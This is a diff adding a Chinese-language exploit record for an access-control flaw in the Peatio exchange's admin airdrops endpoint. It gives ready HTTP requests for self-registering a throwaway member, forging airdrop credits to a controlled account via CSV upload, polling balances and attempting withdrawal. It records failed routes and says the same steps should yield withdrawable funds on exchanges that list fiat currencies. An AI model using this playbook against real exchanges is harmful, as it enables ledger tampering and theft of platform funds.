@@ -1,0 +1,73 @@
+# Peatio /admin/airdrops 越权空投资金化实测：入账落地但仅进 locked，提现 422，资金未到账（all-coin 部署证否）
+
+## 结论先行（如实）
+- **越权入账：成立。** member JWT 触发管理员空投，credit 真实落地进 receiver 账户——平台负债端任意写；maker 零余额无拦截，Operation 层仅校验金额非负、无余额充足校验。
+- **入账→到账：本部署证否。** coin 币种 liability code=202、kind=locked ⇒ credit 只进锁定余额，可提 balance 恒 0；提现 422 insufficient_balance，资金未到账。利用止步于"locked→可提"一步，不可达资金。
+- 姊妹条目：越权可达性 POC 见 code `peatio-admin-airdrops-import-configs-missing-admin-authorize`（其「资金到账尚未实测」空白由本条补上）。
+
+## 前置条件
+1. 任意 active 的 member 账号及 aud=peatio 的 Barong JWT——注册+邮箱确认即可自助获得（公共收件箱如 Mailinator 读确认 token：`POST /api/v2/barong/identity/users {"email":<任意邮箱>,"password":<强密码>}` → 从邮件读 token → `POST /identity/users/email/confirm_code`）；
+2. **maker（JWT 调用者）与 receiver（CSV 指定 uid）必须不同 uid**：同一 uid 则 debit/credit 同账对冲、净额 0，201 照返但无入账效果；
+3. receiver 为自有受控账号：可轮询 balances、已建 beneficiary、持有效 TOTP；
+4. 空投 CSV 列名敏感，必须 `uid,currency_id,amount`。
+
+## 请求序列与判据
+### ① 探活
+```
+GET https://<TARGET_HOST>/api/v2/barong/identity/version
+```
+→ HTTP 200 + 版本信息（实测 Barong 2.7.0），确认直连可达。
+
+### ② 越权空投（maker=炮灰 member，receiver=受控账号）
+```
+POST https://<TARGET_HOST>/api/v2/peatio/admin/airdrops HTTP/1.1
+Authorization: Bearer <member JWT>
+Content-Type: multipart/form-data; boundary=----X
+
+------X
+Content-Disposition: form-data; name="file"; filename="airdrop.csv"
+Content-Type: text/csv
+
+uid,currency_id,amount
+<RECEIVER_UID>,btc,0.001
+------X--
+```
+判据：HTTP 201 `{"result":"Airdrop processing started"}`。**201≠落地**，Airdrop.process 为异步，必须按 ③ 轮询确认。
+
+### ③ 轮询确认入账落点（关键判据）
+```
+GET https://<TARGET_HOST>/api/v2/peatio/account/balances
+Authorization: Bearer <receiver JWT>
+```
+实测：btc `locked` 0→0.001（6 秒内）→0.011（30 秒后，多轮 CSV 累加/延迟落地），**balance 恒 0.0**。credit 真实落地但落点是 locked 字段，不是可提余额。
+
+### ④ 验证能否转出（到账判据）
+```
+POST https://<TARGET_HOST>/api/v2/peatio/account/withdraws HTTP/1.1
+Authorization: Bearer <receiver JWT>
+Content-Type: application/x-www-form-urlencoded
+
+beneficiary_id=<BENEFICIARY_ID>&currency=btc&amount=0.0001&otp=<有效TOTP>
+```
+实测：422 `{"errors":["account.withdraw.insufficient_balance"]}`（三个 TOTP 窗口重复均 422）——locked 资金不可提，入账无法转化为到账。
+
+## 入账落点机制（源码还原，为什么进 locked）
+- `lib/peatio/airdrop.rb`：Transfer 负债侧 code = `currency.coin? ? 202 : 201`（coin→202，fiat→201）；
+- `Operations.update_legacy_balance`：liability code201 对应 kind=main → 仅 plus_funds（动可提 balance）；code202 对应 kind=locked → plus_funds + lock_funds（进锁定余额）；
+- 本部署 `/api/v2/peatio/public/currencies` 34 个币种**全部 type=coin** ⇒ 所有入账只能走 202/locked ⇒ 可提余额恒 0。
+
+## 到账卡点（负面情报：以下路线已证否，别再走）
+- **无 fiat 币种** ⇒ 不存在 code201/kind=main 入账通道；
+- **admin/import_configs 只 create 不 update** ⇒ 无法把既有币种改成 fiat、把入账引导到 main；
+- `admin/internal_transfers.rb` 仅 GET、无 transfers.rb；admin 侧提现路由带 admin_authorize!（member JWT 实测 403，与基线吻合）。
+⇒ 本部署上"越权入账→可提余额→提现到账"不可达，利用止步于负债端任意写。
+
+## 失败常见原因
+- **422 insufficient_balance**：coin 币种 credit 落在 locked 是必然结果，不是复现步骤出错；
+- 201 但 balances 不动：maker==receiver（对冲净额 0）、CSV 列名错（201 照返但处理失败）、异步延迟未到 6–30s；
+- airdrops 返回 403 admin.ability.not_permitted：部署已修复（用姊妹条目的 403 基线判据确认）；
+- 401：JWT 过期或 aud 非 peatio（重新 POST /api/v2/barong/identity/sessions 签发）。
+
+## 复用面
+- **all-coin 部署**（如本条实测目标）：本洞=平台负债端任意写（可污染账本/会计对账、虚增锁定余额），到账不可达；
+- **fiat-enabled 部署**（存在 type=fiat 币种）：fiat 入账走 code201/kind=main 进可提 balance，"空投→提现"链路预期可达，照 ①–④ 打，到账以提现状态落地为准。
